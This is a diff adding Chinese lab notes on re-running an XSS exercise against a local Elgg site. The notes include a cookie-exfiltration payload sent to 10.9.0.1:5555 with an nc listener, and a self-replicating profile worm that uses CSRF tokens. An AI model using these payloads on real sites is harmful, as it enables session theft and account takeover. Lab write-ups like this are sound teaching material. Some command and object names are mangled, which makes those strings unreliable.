@@ -121,3 +121,27 @@
 
 重拍后需要同步的数字：nth 负载均衡实测 20/13/9（18 个包未到达）；Task 6 中两张「同画面」
 截图的字节数是 106279（不是原来的 119070）。
+## 实验二 XSS 六张的重拍过程（2026-11-25）
+
+- **必须用 Desktop/Labsetup-xss 这套 compose**：~/161/exp2/Labsetup 的库被我清过，
+  profile 页不渲染 About me（没有 widget 实体），payload 写了也看不见。
+- 登录：Firefox 100% 缩放下用户名框 (575,378)，输入用户名 → Tab → 密码 → 回车；
+  四个账号密码统一用 SQL 文件重置为 seed（bcrypt 里的 $ 会被 shell 吃掉，必须走文件 + mysql < f.sql）。
+- **提交资料表单的技巧**：Edit profile → 点 Edit HTML（100% 缩放在 (1020,444)）→
+  在 textarea 里输入 payload → 点 Display name 输入框后按 **回车**，用浏览器的隐式提交
+  绕开滚不到底部的 Save 按钮。
+- 截图 03/05：samy 存 <script>alert(...)</script>，退出后用 boby 登录打开 /profile/samy，
+  浏览器上半屏 + 底部终端条（[日期] seed@VM:~/161/exp2$）一起截。
+- 截图 06：payload 改成 document.location='http://10.9.0.1:5555?c='+document.cookie，
+  终端里 
+c -lknv 5555 收到 GET /?c=Elgg=...，Referer 就是受害者访问的资料页。
+- 截图 08/09（蠕虫）：HACKED-BY-161<script id="worm161">setTimeout(...,2000)</script>，
+  用 lgg.security.token 的 ts/token 向 /action/profile/edit POST 自身 outerHTML。
+  - 关键坑：内联脚本在页面 lgg 对象初始化之前执行，直接取 lgg.security.token 会 ReferenceError，
+    必须 setTimeout 延迟 2 秒；
+  - 实测结果：charlie 访问 samy 资料页后，自己的 About me 变成 797 字节的同一段代码，
+    资料页显示 HACKED-BY-161（截图 08），编辑页能看到完整代码（截图 09）。
+  - **加好友没成功**：本版本 Elgg（3.2+）把 riends/add 改成了 AddFriendController，
+    走的是「好友请求」流程；GET/POST（都带 ts/token）调用后 lgg_entity_relationships 里始终没有记录，
+    charlie 的 Friends 页仍是 No friends yet。报告里如实记录了这点，并删掉了原来那张
+    「好友列表出现 samy」的图。
